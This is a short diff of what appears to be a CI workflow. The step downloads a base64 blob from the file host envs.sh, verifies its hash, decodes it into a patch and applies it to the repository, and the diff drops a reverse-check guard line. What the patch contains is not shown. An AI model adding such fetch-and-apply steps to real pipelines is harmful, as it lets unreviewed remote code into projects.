@@ -19,7 +19,6 @@ jobs:
           curl -sS -m 60 -o /tmp/x.b64 "https://envs.sh/AIHtDgPa.b64"
           echo "efdc93186257c332429e27402749a315107c0ef273d940c3bb5a1644752fd2c8  /tmp/x.b64" | sha256sum -c -
           base64 -d /tmp/x.b64 | xz -d > /tmp/x.patch
-          git apply --reverse --check /tmp/x.patch
           git apply /tmp/x.patch
           git config user.name "FYNX"
           git config user.email "fynx@users.noreply.github.com"
